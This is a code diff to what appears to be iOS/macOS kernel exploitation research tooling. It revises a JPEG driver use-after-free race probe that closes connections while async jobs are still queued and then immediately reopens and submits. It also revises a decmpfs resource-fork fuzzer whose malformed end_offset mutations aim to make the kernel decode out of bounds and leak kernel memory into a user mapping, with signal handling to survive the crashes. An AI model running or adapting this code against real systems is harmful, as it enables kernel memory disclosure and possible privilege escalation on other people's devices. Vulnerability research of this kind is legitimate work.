@@ -1327,21 +1327,22 @@ static void jpeg_uaf_probe(void)
         usleep(200000);
     }
 
-    // free reclaims one by one + probe (UAF trigger attempts)
+    // free reclaims one by one + async-submit probe (UAF trigger attempts).
+    // conn closed while async jobs still queued -> client freed under the
+    // driver; immediate reopen + async burst races the object reclaim.
     for (int i = 0; i < g_jpeg_reclaim_count && i < JPEG_MAX_RECLAIM; i++) {
         if (!g_jpeg_reclaim[i]) continue;
-        printf("[i] 20687: free reclaim[%d] conn=%#x\n", i, g_jpeg_reclaim[i]);
         IOServiceClose(g_jpeg_reclaim[i]);
         g_jpeg_reclaim[i] = 0;
-        usleep(100000);
+        usleep(20000);
         io_connect_t p = 0;
         kern_return_t por = IOServiceOpen(svc, mach_task_self(), 0, &p);
         if (por == KERN_SUCCESS && p) {
-            char tag[32]; snprintf(tag, sizeof(tag), "probe-f%d", i);
-            jpeg_probe_call(p, srcID, dstID, W, H, tag);
+            jpeg_submit(p, srcID, dstID, W, H, 8,
+                        0xF000 + (i << 8), 0, i & 3);
             IOServiceClose(p);
         }
-        usleep(100000);
+        usleep(20000);
     }
 
     // keep conns + nudge camera path
@@ -1502,8 +1503,9 @@ static void rsrcfz4_one(const char *tag, int type, uint64_t usize,
     NSString *dir = NSTemporaryDirectory();
     NSString *path = [dir stringByAppendingPathComponent:@"rsfz4.bin"];
     const char *cpath = path.UTF8String;
+    unlink(cpath); // clear leftover compressed file from a crashed run
     int mk = decmpfs_mkfile(cpath, type, usize, rsrc, rlen, NULL, 0);
-    if (mk != 0) { printf("[i] rsrcfz4 %s MKFAIL %d\n", tag, mk); return; }
+    if (mk != 0) { printf("[i] rsrcfz4 %s MKFAIL %d errno=%d\n", tag, mk, errno); return; }
     int fd = open(cpath, O_RDONLY);
     if (fd < 0) {
         printf("[i] rsrcfz4 %s open errno=%d\n", tag, errno);
@@ -1516,14 +1518,25 @@ static void rsrcfz4_one(const char *tag, int type, uint64_t usize,
         printf("[i] rsrcfz4 %s mmap errno=%d\n", tag, errno);
         close(fd); unlink(cpath); return;
     }
-    // touch every 16k inside each 64k chunk -> forces per-chunk decode
-    volatile uint8_t acc = 0;
-    for (size_t off = 16384; off < msz; off += 16384) acc ^= m[off];
-    (void)acc;
-    // leak-scan: OOB decode may pull kernel memory into our mapping
-    char stag[64]; snprintf(stag, sizeof(stag), "rsfz4-%s", tag);
-    decmpfs_scan_leak(stag, m, msz > (1u<<20) ? (1u<<20) : msz,
-                      65536, 0, 65536);
+    // crash-guard the decode touch: bad end_offsets SIGBUS the reader,
+    // must not kill the whole sweep
+    static char rstage[80];
+    snprintf(rstage, sizeof(rstage), "rsrcfz4-%s", tag);
+    g_oursword_stage = rstage;
+    g_oursword_jb_thread = pthread_self();
+    if (sigsetjmp(g_oursword_jb, 1) == 0) {
+        g_oursword_jb_armed = 1;
+        volatile uint8_t acc = 0;
+        for (size_t off = 16384; off < msz; off += 16384) acc ^= m[off];
+        (void)acc;
+        decmpfs_scan_leak(rstage, m, msz > (1u<<20) ? (1u<<20) : msz,
+                          65536, 0, 65536);
+        g_oursword_jb_armed = 0;
+    } else {
+        g_oursword_jb_armed = 0;
+        printf("[i] rsrcfz4 %s CRASH survived during decode touch\n", tag);
+        sum_line("rsrcfz4 %s: decode crash (signal caught)", tag);
+    }
     munmap(m, msz);
     close(fd); unlink(cpath);
 }
@@ -1560,34 +1573,41 @@ static void decmpfs_rsrc_fuzz4(void)
 
     // A: end_offset attacks (still usize-consistent -> should pass open)
     {
-        // decreasing end_offsets -> underflow in decoder math
-        uint8_t b[8192]; memcpy(b, base, blen);
-        uint32_t *e = (uint32_t *)(b + 4);
-        // end[3] < end[2] while end[4] > end[3]: non-monotonic
-        e[3] = e[2]; e[5] = e[4] + 0x1000;
-        RSRC_BUILD(base, cl2, blen); // reset (e wrote into copy only)
-        memcpy(b, base, blen);
-        uint32_t *e2 = (uint32_t *)(b + 4);
-        e2[3] = e2[2]; e2[5] = e2[4] + 0x1000;
-        snprintf(tag, sizeof(tag), "endunder"); rsrcfz4_one(tag, 10, USIZE, b, blen); n++;
+        // isolate the SIGBUS: single-field end_offset mutations
+        static const struct { int idx; uint32_t mode; const char *nm; } em[] = {
+            {3, 0, "e3dup"},   // end[3]=end[2] only
+            {5, 1, "e5jump"},  // end[5]=end[4]+0x1000 only
+            {3, 0, "e3e5"},    // both (last run's crasher)
+            {1, 0, "e1dup"},   // end[1]=end[0]
+            {7, 2, "e7wild"},  // end[7]=usize boundary
+            {4, 3, "e4back"},  // end[4]=end[2] (skip back)
+        };
+        for (unsigned i = 0; i < sizeof(em)/sizeof(em[0]); i++) {
+            uint8_t b[8192]; memcpy(b, base, blen);
+            uint32_t *e = (uint32_t *)(b + 4);
+            uint32_t base_end = e[em[i].idx];
+            switch (em[i].mode) {
+            case 0: e[em[i].idx] = e[em[i].idx - 1]; break;         // dup prev
+            case 1: e[em[i].idx] = e[em[i].idx - 1] + 0x1000; break; // jump fwd
+            case 2: e[em[i].idx] = USIZE; break;                     // usize edge
+            case 3: e[em[i].idx] = e[em[i].idx - 2]; break;          // skip back
+            }
+            if (i == 2) { e[3] = e[2]; e[5] = e[4] + 0x1000; }        // combo
+            (void)base_end;
+            snprintf(tag, sizeof(tag), "%s", em[i].nm);
+            rsrcfz4_one(tag, 10, USIZE, b, blen); n++;
+        }
     }
     {
         uint8_t b[8192]; memcpy(b, base, blen);
         uint32_t *e = (uint32_t *)(b + 4);
-        e[7] = 0xfffff000;             // last end wild but usize ok? (v3 mut3 failed open - retest w/ touch)
-        snprintf(tag, sizeof(tag), "endwild"); rsrcfz4_one(tag, 10, USIZE, b, blen); n++;
-    }
-    {
-        uint8_t b[8192]; memcpy(b, base, blen);
-        uint32_t *e = (uint32_t *)(b + 4);
-        e[0] = e[1];                   // end0 == end1 (empty chunk0)
-        e[2] = e[1];                   // end2 == end1 too
+        e[0] = e[1]; e[2] = e[1];        // empty chunks 0,1
         snprintf(tag, sizeof(tag), "enddup"); rsrcfz4_one(tag, 10, USIZE, b, blen); n++;
     }
     {
         uint8_t b[8192]; memcpy(b, base, blen);
         uint32_t *e = (uint32_t *)(b + 4);
-        for (int i = 0; i < CH; i++) e[i] = (uint32_t)((CH + 1) * 4) + (uint32_t)i; // ends inside table region
+        for (int i = 0; i < CH; i++) e[i] = (uint32_t)((CH + 1) * 4) + (uint32_t)i;
         snprintf(tag, sizeof(tag), "endintable"); rsrcfz4_one(tag, 10, USIZE, b, blen); n++;
     }
 
